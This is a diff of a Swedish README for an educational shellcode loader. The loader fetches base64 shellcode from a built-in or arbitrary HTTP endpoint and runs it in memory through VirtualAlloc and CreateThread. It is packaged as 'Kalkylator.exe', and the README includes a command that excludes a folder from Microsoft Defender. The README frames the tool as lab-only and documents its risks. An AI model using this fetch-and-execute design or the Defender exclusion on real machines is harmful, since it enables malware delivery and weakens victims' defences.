@@ -24,7 +24,7 @@ Språk: [English](README.md) | **Svenska**
 > [!WARNING]
 > **Endast i en isolerad labbmiljö.** NorthDetect Loader kör shellcode i sitt eget minne. Det är tekniken en trojan använder. Kör det bara på system du äger, eller på system där du har skriftligt tillstånd. Att lura någon att köra en payload är obehörigt åtkomst till en dator, oavsett avsikten.
 >
-> Demopayloaden är ofarlig: den öppnar bara Räknaren. **Den som svarar på adressen i `endpoint.txt` bestämmer vad som körs.** Loadern har ingen fallback och kontrollerar inte vad endpointen svarar. Det här verktyget försöker inte komma förbi ett antivirusprogram, och det är inte byggt för det.
+> Demopayloaden är ofarlig: den öppnar bara Räknaren. **Loadern kör det som endpointen svarar och kontrollerar inte vad byteen gör: endpointen inuti programmet som standard, eller den som svarar på adressen i `endpoint.txt`.** Det här verktyget försöker inte komma förbi ett antivirusprogram, och det är inte byggt för det.
 
 ## Innehåll
 
@@ -39,25 +39,29 @@ Språk: [English](README.md) | **Svenska**
 
 ## Projektöversikt
 
-NorthDetect Loader är en loader för utbildning, säkerhetsforskning och labbtestning med skriftligt tillstånd. Det är **ett Pythonprogram, `loader.py`**, utan något eget fönster. Det hämtar shellcode från en REST-endpoint med valfri adress med biblioteket `requests`: endpointen svarar med JSON, och loadern kör byteen i sitt eget minne på 64-bitars Windows. Demopayloaden öppnar Räknaren och ingenting annat.
+NorthDetect Loader är en loader för utbildning, säkerhetsforskning och labbtestning med skriftligt tillstånd. Det är **ett Pythonprogram, `loader.py`**, utan något eget fönster. Programmet har en endpoint och demopayloaden inuti: det serverar payloaden på den endpointen, hämtar den därifrån med biblioteket `requests`, eller från valfri endpoint vars adress ges, och kör byteen i sitt eget minne på 64-bitars Windows. Demopayloaden öppnar Räknaren och ingenting annat.
 
-Loadern startar inget program själv. `loader.py` har ingen `subprocess`, ingen `startfile`, och texten `calc.exe` finns inte i den. Räknaren kommer från shellcoden.
+Loadern startar inget program själv. `loader.py` har ingen `subprocess` och ingen `startfile`; texten `calc.exe` finns en gång, i en kommentar ovanför demopayloaden. Räknaren kommer från shellcoden.
 
-Ägaren bestämde den här formen den 2026-12-16. C-byggaren och dess fönsterprogram har tagits bort ur filförvaret; de finns kvar i githistoriken (commit `830290c` och tidigare). **Inget är publicerat än**: ägaren testar i Windows-VM:n först och godkänner sedan pushen.
+Ägaren bestämde sig för en loader i Python den 2026-12-16 och för endpointen inuti den den 2026-12-17. C-byggaren och dess fönsterprogram har tagits bort ur filförvaret; de finns kvar i githistoriken (commit `830290c` och tidigare). **Inget är publicerat än**: ägaren testar i Windows-VM:n först och godkänner sedan pushen.
 
 ### Komponenter och filer
 
-| Fil | Vad den är |
-| --- | --- |
-| `loader.py` | Loadern. Hela programmet: kommandoraden, hämtningen med `requests` och minnesstegen |
-| `identity.py` | Terminalens utseende: banner, färger, raderna `[INFO ]`, `[ OK  ]`, `[FAIL ]` och `VERSION` |
-| `endpoint_server.py` | Referensendpointen. Bara Pythons standardbibliotek |
-| `build_exe.py` | Bygger `Kalkylator.exe` och `Endpoint.exe` på Windows med PyInstaller |
-| `make_release.py` | Skriver `windows/SHA256SUMS` och paketet `dist/northdetect-loader-0.2.0-win64.zip` |
-| `windows/` | `endpoint.txt` och `Readme.txt`. **`Kalkylator.exe` och `Endpoint.exe` finns inte än** |
-| `endpoint.txt` (rot) | Samma adress, för `python loader.py` utan argument från källkoden |
-| `tests/` | 31 testfunktioner; sviten samlar 41 tester |
-| `.github/workflows/tests.yml` | Kör testen på `ubuntu-2025` och `windows-2025`. Inte körd än |
+| Fil | Rader | Vad den är |
+| --- | --- | --- |
+| `loader.py` | 257 | Loadern, med endpointen och demopayloaden inuti. Hela programmet |
+| `identity.py` | 139 | Den visuella identiteten i terminalen: bannern, färgerna, raderna `[INFO ]`, `[ OK  ]`, `[FAIL ]` och `VERSION` |
+| `build_exe.py` | 73 | Bygger `Kalkylator.exe` på Windows med PyInstaller |
+| `make_release.py` | 58 | Skriver `windows/SHA256SUMS` och paketet `dist/northdetect-loader-0.2.0-win64.zip` |
+| `windows/Readme.txt` | | Engelsk text för den som laddar ner paketet |
+| `windows/Kalkylator.exe`, `windows/SHA256SUMS` | | **Finns inte än.** Ägaren bygger programmet på Windows och kopierar det till `windows/`; `make_release.py` skriver kontrollsumman |
+| `tests/test_loader.py` | | 22 testfunktioner; 31 tester |
+| `tests/test_identity.py` | | 4 tester av bannern och färgerna |
+| `tests/test_make_release.py` | | 4 tester av paketet |
+| `tests/test_build_exe.py` | | 3 tester av byggnadsskriptet |
+| `pytest.ini` | 4 | `testpaths = tests` |
+| `.github/workflows/tests.yml` | 34 | Kör testen på `ubuntu-2025` och `windows-2025`. Inte körd än |
+| `handover/` | | Dokument från den pausade Toolkit-integrationen. De beskriver C-byggaren från 2026-12-08 och lämnas som de är |
 
 ### Varför det byggdes
 
@@ -75,11 +79,12 @@ Det här är ägarens återgivning av lärarens ord, inte lärarens ursprungliga
 | --- | --- |
 | Loadrar och payloader | `run()` tar minne, kopierar in byteen och startar en tråd där |
 | HTTP med `requests` | En `GET` med timeouts, en statuskontroll, JSON och base64 i `fetch()` |
+| En HTTP-endpoint | `http.server` i loaderns tråd, startad av `start_endpoint()` |
 | Minneshantering i Windows | `VirtualAlloc`, `VirtualProtect`, `VirtualFree`: allokera, ändra skyddet, frigöra |
 | Trådar | `CreateThread` kör payloaden; `WaitForSingleObject` väntar på den |
 | `ctypes` och Windows API | `argtypes` och `restype` för varje funktion i `kernel32.dll` |
-| Pythons `argparse` | Adressen som ett valfritt argument, `--version`, `--help` |
-| Testning | 31 testfunktioner; testen med byte som körs i minnet använder sex ofarliga byte |
+| Pythons `argparse` | Adressen som ett valfritt argument, `--payload`, `--version`, `--help` |
+| Testning | 33 testfunktioner; testen med byte som körs i minnet använder sex ofarliga byte |
 | Detektering | Defenders reaktion på C-programmen i de tidigare versionerna |
 
 ### Uppgiften från 2026-12-15 och hur loadern uppfyller den
@@ -92,10 +97,10 @@ På engelska: the first assignment is the `requests` library for interacting wit
 
 | Krav | Hur loadern uppfyller det | Status |
 | --- | --- | --- |
-| Biblioteket `requests` | `fetch()` gör en `requests.get(address, timeout=(5, 10))` vid `loader.py:72` | Observerat på Linux |
-| Valfri adress, så länge JSON kommer från den | Adressen är argumentet, eller första raden i `endpoint.txt` bredvid programmet; svaret måste vara JSON med fältet `payload` i base64 | Observerat på Linux: referensendpointen och åtta svar utan payload |
-| Shellcode som är en räknare, inte ett program som loadern startar | `run()` kör byteen i minnet: `VirtualAlloc` vid `loader.py:126`, `CreateThread` vid `loader.py:134`. `loader.py` har ingen `subprocess`, ingen `startfile` och ingen `calc.exe` | **Inte verifierat på Windows.** Payloaden hämtades på Linux; minnesstegen har aldrig körts |
-| Läraren ska bara klicka | `Kalkylator.exe` (loadern) och `Endpoint.exe` (referensendpointen), byggda med PyInstaller | **Inte byggda än.** |
+| Biblioteket `requests` | `fetch()` gör en `requests.get(address, timeout=(5, 10))` vid `loader.py:147` | Observerat på Linux |
+| Valfri adress, så länge JSON kommer från den | Adressen är argumentet, eller första raden i `endpoint.txt` bredvid programmet när filen finns; utan båda endpointen inuti programmet. Svaret måste vara JSON med fältet `payload` i base64 | Observerat på Linux |
+| Shellcode som är en räknare, inte ett program som loadern startar | `run()` kör byteen i minnet: `VirtualAlloc` vid `loader.py:201`, `CreateThread` vid `loader.py:209`. `loader.py` har ingen `subprocess`, ingen `startfile` och `calc.exe` bara i en kommentar | **Inte verifierat på Windows.** Payloaden hämtades på Linux; minnesstegen har aldrig körts |
+| Läraren ska bara klicka | `Kalkylator.exe`: ett program med endpointen och demopayloaden inuti, byggt med PyInstaller | **Inte byggt än.** |
 
 ## Hur loaderdemonstrationen fungerar
 
@@ -105,14 +110,14 @@ På engelska: the first assignment is the `requests` library for interacting wit
 sequenceDiagram
     actor T as The user
     participant L as Loader (Kalkylator.exe)
-    participant E as Endpoint (Endpoint.exe)
+    participant E as The endpoint inside the loader
     participant M as Memory of the loader
     participant S as Shellcode
     participant C as Calculator
     T->>L: Double-click
-    L->>L: Read endpoint.txt
-    L->>E: GET http://127.0.0.1:8000/payload
-    E-->>L: 200, JSON with payload in base64
+    L->>E: Serve the payload on the loopback address, port 8000
+    L->>E: GET /payload over HTTP (requests)
+    E-->>L: Log the request, answer 200 with JSON
     L->>M: VirtualAlloc, copy the bytes, VirtualProtect
     L->>S: CreateThread at the start of the memory
     S->>C: Start Calculator
@@ -123,19 +128,23 @@ sequenceDiagram
 
 ### Vad som händer när programmet startar
 
-1. Bannern skrivs vid varje start (`loader.py:155`), utom vid `--version`.
-2. Adressen: argumentet, eller utan argument första raden i `endpoint.txt` bredvid programmet. Filen läses som UTF-8, med eller utan Anteckningars markör i början. `endpoint_file()` hittar den bredvid `loader.py`, och bredvid exe-filen när loadern är byggd.
-3. `[INFO ] GET <address>`, sedan `fetch()`: **en** `requests.get` med fem sekunder för anslutningen och tio för svaret.
-4. Svaret måste ha status 200 och vara JSON. Fältet `payload` måste vara text; `base64.b64decode(field, validate=True)` ger byteen, och de får inte vara tomma.
-5. `[ OK  ] Payload from the endpoint: <N> bytes`.
-6. `run()` kör byteen i loaderns eget minne, genom `ctypes` och `kernel32.dll`: `VirtualAlloc` (reservera och allokera, läsbart och skrivbart), `ctypes.memmove` (kopiera byteen), `VirtualProtect` (läsbart och körbart), `CreateThread` vid början av minnet, `WaitForSingleObject` utan tidsgräns, `GetExitCodeThread`, sedan `VirtualFree` i en `finally` och `CloseHandle`. Funktionen returnerar trådens slutkod.
-7. `[ OK  ] The payload thread has ended with code <n>`; programmet avslutas med kod 0.
+1. `main()` läser kommandoraden: ett valfritt argument, adressen; `--payload <fil>`; `--version`; `--help`.
+2. Bannern skrivs vid varje start (`loader.py:235`), utom vid `--version`. `--help` visar bannern som den första delen av hjälpmenyn.
+3. `endpoint_payload()`: demopayloaden, eller innehållet i filen från `--payload`.
+4. `start_endpoint()` startar **endpointen inuti programmet** i en bakgrundstråd på `127.0.0.1`, port `8000` (`ENDPOINT`, `loader.py:48`), och skriver `[ OK  ] Endpoint http://127.0.0.1:8000/payload serves <N> bytes`. Är adressen redan upptagen av ett annat program startar inte endpointen, ingenting skrivs om det och loadern går vidare (observerat i ett test).
+5. `endpoint_address()`: adressen är argumentet. Utan argument är den första raden i `endpoint.txt` bredvid programmet, **om filen finns**. Utan båda är det endpointen inuti programmet. `endpoint_file()` hittar filen bredvid `loader.py`, och bredvid exe-filen när loadern är byggd. Filen läses som UTF-8, med eller utan Anteckningars markör i början. En `endpoint.txt` som finns och är tom är ett fel.
+6. `[INFO ] GET <address>`, sedan `fetch()`: **en** `requests.get` med fem sekunder för anslutningen och tio för svaret (`loader.py:147`). Begäran går över HTTP till endpointen, också när det är den inuti programmet.
+7. Endpointen loggar begäran **innan** den svarar (`loader.py:89`): `[INFO ] 127.0.0.1 GET /payload 200 python-requests/<version>`.
+8. Svaret måste ha status 200. `answer.json()` läser JSON. Fältet `payload` måste vara text; `base64.b64decode(field, validate=True)` ger byteen, som inte får vara tomma.
+9. `[ OK  ] Payload from the endpoint: <N> bytes`.
+10. `run()` kör byteen i loaderns eget minne, genom `ctypes` och `kernel32.dll`: `VirtualAlloc` (reservera och allokera, läsbart och skrivbart), `ctypes.memmove` (kopiera byteen), `VirtualProtect` (läsbart och körbart), `CreateThread` vid början av minnet, `WaitForSingleObject` utan tidsgräns, `GetExitCodeThread`, sedan `VirtualFree` i en `finally` och `CloseHandle`. Funktionen returnerar trådens slutkod. `argtypes` och `restype` är satta för varje funktion.
+11. `[ OK  ] The payload thread has ended with code <n>`; programmet avslutas med kod 0, och endpointen inuti det avslutas med programmet.
 
-Varje fel ger en rad `[FAIL ] <reason>` på felutmatningen och slutkod 1. Utan ett svar skriver loadern en rad med orsaken och avslutas. Programmet är aldrig tyst.
+Varje fel ger en rad `[FAIL ] <reason>` på felutmatningen och slutkod 1. Programmet är aldrig tyst.
 
 ### Vad som skickas och tas emot
 
-Begäran, så som referensendpointen tog emot den den 2026-12-16:
+Begäran, så som endpointen tog emot den den 2026-12-16:
 
 ```text
 Host: 127.0.0.1:45965
@@ -145,7 +154,7 @@ Accept: */*
 Connection: keep-alive
 ```
 
-En `GET`. Ingen kropp, ingen kaka, inget namn, ingenting från datorn. Referensendpointens svar, status 200 med `Content-Type: application/json; charset=utf-8`:
+En `GET`. Ingen kropp, ingen kaka, inget namn, ingenting från datorn. Endpointens svar, status 200 med `Content-Type: application/json; charset=utf-8`:
 
 ```text
 {"payload": "<the 296 bytes of the demo payload in base64>"}
@@ -153,10 +162,10 @@ En `GET`. Ingen kropp, ingen kaka, inget namn, ingenting från datorn. Referense
 
 ## Kommandoradsgränssnitt
 
-Loadern tar ett valfritt argument, adressen. Hjälpmenyn, `python3 loader.py --help`, observerad den 2026-12-16 vid 80 tecken:
+Loadern tar ett valfritt argument, adressen. Hjälpmenyn, `python3 loader.py --help`, observerad den 2026-12-17 vid 80 tecken:
 
 ```text
-usage: loader.py [-h] [--version] [address]
+usage: loader.py [-h] [--payload PAYLOAD] [--version] [address]
 
        N
        |
@@ -173,63 +182,77 @@ usage: loader.py [-h] [--version] [address]
        S           v0.2.0 | (c) 2026 Jennie Söderlund Lärkfors
 
 NorthDetect Loader is a loader for education, security research and lab
-testing with written permission. It fetches shellcode from a REST endpoint of
-any address with the library requests: the endpoint answers with JSON, and the
-loader runs the bytes in its own memory on 64-bit Windows. The demo payload
-opens Calculator and nothing else.
+testing with written permission. It serves the demo payload on an endpoint
+inside the program, fetches it from there with the library requests, or from
+any endpoint whose address is given, and runs the bytes in its own memory on
+64-bit Windows. The demo payload opens Calculator and nothing else.
 
 positional arguments:
-  address     the endpoint's http:// or https:// address; without it, the
-              first line of endpoint.txt next to the program
+  address            any http:// or https:// address that answers with JSON;
+                     without it, the first line of endpoint.txt next to the
+                     program, else the endpoint inside the program
 
 options:
-  -h, --help  show this help message and exit
-  --version   show program's version number and exit
+  -h, --help         show this help message and exit
+  --payload PAYLOAD  raw shellcode in a .bin file that the endpoint inside the
+                     program serves, for an isolated lab only. Without it the
+                     demo payload is served
+  --version          show program's version number and exit
 
 examples:
-  python loader.py http://127.0.0.1:8000/payload   # the address as the argument
-  python loader.py                                 # the first line of endpoint.txt next to loader.py
+  python loader.py  # the endpoint inside the program, else endpoint.txt
+  python loader.py http://10.0.0.5:8000/payload  # any endpoint with JSON
 ```
 
 I en terminal är rosetten mörkgrön, LOADER och versionen turkos, NORTHDETECT vit och tagline gråblå. Färgerna har inte setts på Windows. `python3 loader.py --version` skriver `loader.py 0.2.0`.
 
-Med referensendpointen igång avslutas körningen på Linux före minnesstegen. Observerat:
+`python3 loader.py`, utan argument och utan `endpoint.txt` bredvid, kört två gånger i rad på Linux. Båda körningarna, observerade den 2026-12-17 (bannern kommer först):
 
 ```text
+[ OK  ] Endpoint http://127.0.0.1:8000/payload serves 296 bytes
 [INFO ] GET http://127.0.0.1:8000/payload
+[INFO ] 127.0.0.1 GET /payload 200 python-requests/2.34.2
 [ OK  ] Payload from the endpoint: 296 bytes
 [FAIL ] The loader runs on 64-bit Windows only.
 ```
 
-Slutkod 1. På Windows förväntas nästa rad och Räknaren (inte observerat):
+Slutkod 1. På Windows förväntas sista raden vara den nedan, och Räknaren öppen: inte observerat. Trådens slutkod är vad shellcoden lämnar efter sig; `0` är inte lovat.
 
 ```text
-[ OK  ] The payload thread has ended with code 0
+[ OK  ] The payload thread has ended with code <n>
 ```
 
-Trådens slutkod är vad shellcoden lämnar efter sig; `0` är inte lovat.
+`python3 loader.py http://127.0.0.1:9/payload` (inget lyssnar där), observerat på Linux:
 
-Felraderna, alla observerade på Linux:
+```text
+[ OK  ] Endpoint http://127.0.0.1:8000/payload serves 296 bytes
+[INFO ] GET http://127.0.0.1:9/payload
+[FAIL ] No endpoint answers at http://127.0.0.1:9/payload
+```
 
-| Situation | Rad på felutmatningen | Slutkod |
+Felraderna:
+
+| Situation | Rader | Slutkod |
 | --- | --- | --- |
-| Inget argument och ingen `endpoint.txt` | `[FAIL ] No address: give it as the argument, or write it on one line in endpoint.txt next to the program` | 1 |
-| `endpoint.txt` tom | `[FAIL ] endpoint.txt is empty: write the address on one line` | 1 |
-| Inget lyssnar på adressen | `[INFO ] GET http://127.0.0.1:9/payload` och sedan `[FAIL ] No endpoint answers at http://127.0.0.1:9/payload` | 1 |
-| Adress utan `http://` eller `https://` | `[FAIL ] Not a valid http:// or https:// address: 127.0.0.1:8765/payload` | 1 |
-| Annan sökväg på endpointen | `[FAIL ] The endpoint answers with status 404, not 200` | 1 |
+| Adress utan `http://` eller `https://` | Endpointens rad, sedan `[INFO ] GET <address>` och `[FAIL ] Not a valid http:// or https:// address: <address>` | 1 |
+| Inget lyssnar på den givna adressen | Endpointens rad, `[INFO ] GET <address>`, sedan `[FAIL ] No endpoint answers at <address>` | 1 |
+| Annan sökväg på en endpoint | `[FAIL ] The endpoint answers with status 404, not 200` (varje annan status än 200 nämns) | 1 |
 | Svar som inte är JSON | `[FAIL ] The answer is not JSON` | 1 |
 | JSON utan fältet `payload` som text | `[FAIL ] The JSON has no field "payload" with text` | 1 |
 | Fältet är inte base64 | `[FAIL ] The field "payload" is not base64` | 1 |
 | Fältet är tomt | `[FAIL ] The field "payload" is empty` | 1 |
+| `endpoint.txt` finns men är tom | `[FAIL ] endpoint.txt is empty: write the address on one line` | 1 |
 | Certifikat som datorn inte litar på | `[FAIL ] The certificate of <address> is not trusted by this computer` | 1 |
 | Annat fel från `requests` | `[FAIL ] requests could not get <address>: <the text of requests>` | 1 |
+| `--payload` anger en fil som inte kan läsas | `[FAIL ] The payload file can not be read: <path>` | 1 |
+
+Utan argument och utan `endpoint.txt` misslyckas ingenting: det är det normala fallet, och endpointen inuti programmet frågas.
 
 ## Verifierade ofarliga användningsexempel
 
 ### 1. För läraren: ladda ner och testa
 
-**De två programmen, `Kalkylator.exe` och `Endpoint.exe`, är inte byggda när detta skrivs.** De byggs på 64-bitars Windows med `build_exe.py`; vägen finns i exempel 3. Tills ägaren har byggt dem och godkänt pushen innehåller nedladdningen på GitHub den tidigare C-versionen.
+**`Kalkylator.exe` är inte byggt när detta skrivs.** Det byggs på 64-bitars Windows med `build_exe.py`; vägen finns i exempel 3. Tills ägaren har byggt det och godkänt pushen innehåller nedladdningen på GitHub den tidigare C-versionen.
 
 1. Klicka på den gröna knappen **Code** och sedan **Download ZIP** på filförvarets sida. ZIP-filen innehåller en mapp, `northdetect-loader-main`.
 2. **Innan du packar upp den**, lägg till ett undantag för mappen i Microsoft Defender, i PowerShell som administratör. Demopayloaden är samma som i C-programmen, som Defender upptäckte; om Defender reagerar på Pythonloadern är inte testat.
@@ -237,16 +260,16 @@ Felraderna, alla observerade på Linux:
    ```powershell
    Add-MpPreference -ExclusionPath C:\labb
    ```
+
 3. Packa upp ZIP-filen och öppna mappen `windows` i den.
-4. **Dubbelklicka på `Endpoint.exe`** och låt dess fönster vara öppet. Det är ett konsolprogram: fönstret visar `[ OK  ] Endpoint http://127.0.0.1:8000/payload serves 296 bytes. Ctrl+C stops it.` För varje begäran visar det `[INFO ] 127.0.0.1 GET /payload 200 python-requests/2.34.2`.
-5. **Dubbelklicka på `Kalkylator.exe`.** Dess fönster visar bannern och körningens rader, och Windows egen Räknaren öppnas: det är shellcoden, hämtad från endpointen och körd i loaderns minne. **Väntat, inte observerat:** körningen av de två programmen är det första ägaren testar i Windows-VM:n.
-6. Stäng båda fönstren. **Ta bort Defender-undantaget** när du är klar, i PowerShell som administratör:
+4. **Dubbelklicka på `Kalkylator.exe`.** Ett program, ett fönster. Efter bannern visar fönstret, i den här ordningen: endpointens rad, begäran, endpointens rad för begäran, payloaden, och sedan öppnas Räknaren. Det är shellcoden, hämtad från endpointen inuti programmet och körd i loaderns minne. **Väntat, inte observerat:** raderna står under [Kommandoradsgränssnitt](#kommandoradsgränssnitt); körningen är det första ägaren testar i Windows-VM:n.
+5. Stäng fönstret. **Ta bort Defender-undantaget** när du är klar, i PowerShell som administratör:
 
    ```powershell
    Remove-MpPreference -ExclusionPath C:\labb
    ```
 
-Adressen finns i `endpoint.txt`, en rad: som levererat `http://127.0.0.1:8000/payload`. Ändra raden för att peka loadern på en annan endpoint; ingen ny byggnation behövs. En endpoint på en annan maskin och `https` är inte testade.
+**En annan endpoint.** Ingen `endpoint.txt` följer med. Filen är valfri: för att fråga en annan endpoint skapar du `endpoint.txt` bredvid programmet och skriver adressen på första raden. Ingen ny byggnation behövs. En endpoint på en annan maskin och `https` är inte testade.
 
 ### 2. Kör från källkoden
 
@@ -258,36 +281,28 @@ Ladda ner filförvaret som en ZIP-fil på Linux:
 wget https://github.com/jennie-cyber/northdetect-loader/archive/refs/heads/main.zip
 ```
 
-Starta referensendpointen och loadern i projektets mapp, i två terminaler:
-
-```bash
-python endpoint_server.py
-```
-
-```bash
-python loader.py http://127.0.0.1:8000/payload
-```
-
-Utan argumentet läser loadern adressen från `endpoint.txt` bredvid programmet:
+I projektets mapp räcker ett kommando: programmet serverar demopayloaden på sin egen endpoint och hämtar den därifrån. Med ett argument frågar det den endpointen i stället. `--payload <fil>` får endpointen inuti programmet att servera rå shellcode från en `.bin`-fil, bara i den isolerade labben.
 
 ```bash
 python loader.py
+python loader.py http://10.0.0.5:8000/payload
+python loader.py --payload egen.bin
 ```
 
-Endpointen tar `--host`, `--port` och `--payload <fil>` (rå shellcode i en `.bin`-fil, bara i en isolerad labb).
+En fil som inte kan läsas ger `[FAIL ] The payload file can not be read: <path>`.
 
-### 3. Bygg de två programmen och paketet
+### 3. Bygg programmet och paketet
 
-Bara på 64-bitars Windows, med PyInstaller och requests installerade (`python -m pip install pyinstaller requests`):
+Bara på 64-bitars Windows, med PyInstaller och requests installerade:
 
 ```bash
 python -m pip install pyinstaller requests
 python build_exe.py
 ```
 
-`build_exe.py` kör `python -m PyInstaller --onefile --clean --noconfirm --name Kalkylator loader.py`, och samma sak med `--name Endpoint endpoint_server.py`. Programmen hamnar i `dist/`; kopiera dem till `windows/`. Sedan skriver `python3 make_release.py` `windows/SHA256SUMS` och paketet `dist/northdetect-loader-0.2.0-win64.zip` med `Kalkylator.exe`, `Endpoint.exe`, `endpoint.txt`, `Readme.txt` och `SHA256SUMS`. Utan de två programmen avslutas det med `[FAIL ] Missing in windows: Kalkylator.exe, Endpoint.exe. Build the two programs on 64-bit Windows first: python build_exe.py`.
+`build_exe.py` kör `python -m PyInstaller --onefile --clean --noconfirm --name Kalkylator loader.py`; programmet hamnar i `dist/Kalkylator.exe`, mellanstadierna i `dist/build`. Kopiera `dist/Kalkylator.exe` till `windows/`; `python3 make_release.py` skriver `windows/SHA256SUMS` och paketet `dist/northdetect-loader-0.2.0-win64.zip` med `Kalkylator.exe`, `Readme.txt` och `SHA256SUMS`. Utan programmet avslutas det med `[FAIL ] Missing in windows: Kalkylator.exe. Build the program on 64-bit Windows first: python build_exe.py`.
 
-Paketet finns inte än, så dess storlek och exe-filernas storlek är okända.
+Paketet finns inte än, så dess storlek och exe-filens storlek är okända.
 
 ## Testning
 
@@ -297,27 +312,30 @@ Kör från projektets mapp:
 python3 -m pytest -q
 ```
 
-| Vad | Status den 2026-12-16 |
+| Vad | Status den 2026-12-17 |
 | --- | --- |
-| Testsviten på Linux (Kali Work-VM, Python 3.14.10, requests 2.34.2) | Observerat: `40 passed, 1 skipped in 7.18 s` |
-| Loadern hämtar demopayloaden från referensendpointen och får samma 296 byte; åtta svar utan payload och tre adresser vägras med sin egen rad | Observerat i testen |
-| Adressen från argumentet och från `endpoint.txt`, också bredvid exe-filen när loadern är byggd | Observerat i testen |
-| Referensendpointen svarar JSON, 404 på andra ställen, och loggar varje begäran | Observerat |
+| Testsviten på Linux (Kali Work-VM, Python 3.14.10, requests 2.34.2, pytest 9.1.1) | Observerat: `41 passed, 1 skipped in 8.86 s` (42 tester) |
+| Loadern hämtar demopayloaden från endpointen i `loader.py`, och endpointen loggar `python-requests/` | Observerat i testen |
+| `main()` utan något serverar och hämtar själv och skriver de fem raderna i sin ordning; med `--payload` serverar den filen; med en adress frågar den den och inte endpointen inuti | Observerat i testen |
+| Adressen faller tillbaka på endpointen inuti programmet när det inte finns någon `endpoint.txt` | Observerat i testen |
+| Åtta svar utan payload och tre adresser utan `http://` eller `https://` vägras med sin egen rad | Observerat i testen |
+| `start_endpoint()` serverar en payload på en ledig port och ger upp när adressen är upptagen | Observerat i testen |
+| Demopayloaden i `loader.py` är 296 byte med SHA-256 nedan; endpointen svarar JSON, 404 på andra ställen, och loggar varje begäran | Observerat i testen |
 | Banner, färger och hjälpmeny | Observerat på Linux; färgerna inte sedda på Windows |
-| `run()` på Windows: de fem minnesstegen genom `ctypes` | **Inte verifierat.** Testet `test_run_executes_bytes_in_memory_on_windows` kräver Windows och hoppades över; minnesstegen har aldrig körts någonstans |
+| `run()` på Windows: de fem minnesstegen genom `ctypes` | **Inte verifierat.** På Windows kör fyra tester de sex ofarliga byteen `mov eax, 42; ret`; ingen av de fyra har körts, och minnesstegen har aldrig körts någonstans |
 | Att loadern öppnar Räknaren | **Inte verifierat.** Demopayloaden öppnade Räknaren från C-programmen den 2026-12-15; det är ett argument, inte ett test av `run()` |
-| `Kalkylator.exe` och `Endpoint.exe` | **Inte byggda.** PyInstaller har inte körts; storlek, starttid och beteende är okända |
+| `Kalkylator.exe` | **Inte byggt.** PyInstaller har inte körts; storlek, starttid och beteende är okända |
 | Paketet `northdetect-loader-0.2.0-win64.zip` | Inte gjort än |
-| Defenders reaktion på Pythonloadern och de två exe-filerna | **Inte testat** |
+| Defenders reaktion på Pythonloadern och exe-filen | **Inte testat** |
 | `https`, en endpoint på en annan maskin, en proxy | Inte testat |
 | Arbetsflödet `.github/workflows/tests.yml` | Inte kört än; det startar vid en push till `main` |
-| Sviten på Windows | Väntas ge 38 passed och 3 skipped; inte mätt |
+| Sviten på Windows | Väntas ge 39 passed och 3 skipped; inte mätt |
 
 ## Säkerhetsöverväganden
 
-**Loadern kör det som endpointen svarar.** Den kontrollerar inte vad byteen gör, och den har ingen fallback: utan ett svar skriver den en rad med orsaken och avslutas. Adressen står i en textfil, `endpoint.txt`, bredvid programmet. Den som kan skriva i den mappen, eller som svarar på adressen, bestämmer vad som körs i loaderns minne. Peka den bara på en endpoint du styr, och bara i den isolerade labben.
+**Loadern kör det som endpointen svarar.** Den kontrollerar inte vad byteen gör, och den har ingen fallback: utan ett svar skriver den en rad med orsaken och avslutas. Som standard är endpointen inuti programmet, på loopback-adressen `127.0.0.1`, port `8000`, och den lever så länge som programmet. För att fråga en annan endpoint skapar du `endpoint.txt` bredvid programmet: den som kan skriva i den mappen, eller som svarar på adressen, bestämmer vad som körs i loaderns minne. Lyssnar ett annat program redan på `127.0.0.1:8000` startar loadern ingen egen endpoint utan frågar den adress den har: det som svarar där bestämmer (enligt koden; vägran är observerad i ett test, hämtningen från ett annat program där är inte testad). Peka den bara på en endpoint du styr, och bara i den isolerade labben.
 
-**Demopayloaden är ofarlig.** Den är 296 byte med SHA-256 `8aa47dcf594680ceb9f7e68d8468065109f4b75388d884949a1568675a9b72b2`: Metasploit `windows/x64/exec` med `CMD=C:\Windows\System32\calc.exe`, med byte 229 till 232 ändrade till `E0 1D 2A 0A` så att payloaden bara avslutar sin egen tråd. Den öppnar Räknaren och gör ingenting annat. Den finns som 592 hexadecimala tecken i `endpoint_server.py:32`, så filen innehåller text, inte råa byte.
+**Demopayloaden är ofarlig.** Den är 296 byte med SHA-256 `8aa47dcf594680ceb9f7e68d8468065109f4b75388d884949a1568675a9b72b2`: Metasploit `windows/x64/exec` med `CMD=C:\Windows\System32\calc.exe`, med byte 229 till 232 ändrade till `E0 1D 2A 0A` så att payloaden bara avslutar sin egen tråd. Den öppnar Räknaren och gör ingenting annat. Den finns som 592 hexadecimala tecken vid `loader.py:55`, så filen innehåller text, inte råa byte.
 
 **Tekniken är inte ofarlig.** Med en annan endpoint kan samma loader köra vad som helst. Behandla varje loader som farlig, vad dess upphovsperson än säger om den.
 
@@ -328,7 +346,7 @@ python3 -m pytest -q
 ## Begränsningar
 
 - `run()` på Windows har aldrig körts någonstans. Att loadern öppnar Räknaren är inte verifierat.
-- `Kalkylator.exe` och `Endpoint.exe` är inte byggda, och paketet finns inte.
+- `Kalkylator.exe` är inte byggt, och paketet finns inte.
 - Inget är publicerat än: ägaren testar i Windows-VM:n först och godkänner sedan pushen.
 - Ingen fallback: utan ett svar avslutas loadern med en rad.
 - Loadern körs bara på 64-bitars Windows.
@@ -337,7 +355,7 @@ python3 -m pytest -q
 - Loadern har inget eget fönster. Lockbeteget i uppgiftens exempel, ett program som ser ut som något annat, ingår inte i den här versionen.
 - Lärarens ord är kända bara så som ägaren återgav dem.
 - Ingen licens har valts för filförvaret. Tills en valts är alla rättigheter förbehållna.
-- De två exe-filerna förväntas behöva 64-bitars Windows 10 eller senare, eftersom Python 3.14 gör det; inte testat.
+- Exe-filen förväntas behöva 64-bitars Windows 10 eller senare, eftersom Python 3.14 gör det; inte testat.
 
 ## Dokumentation
 
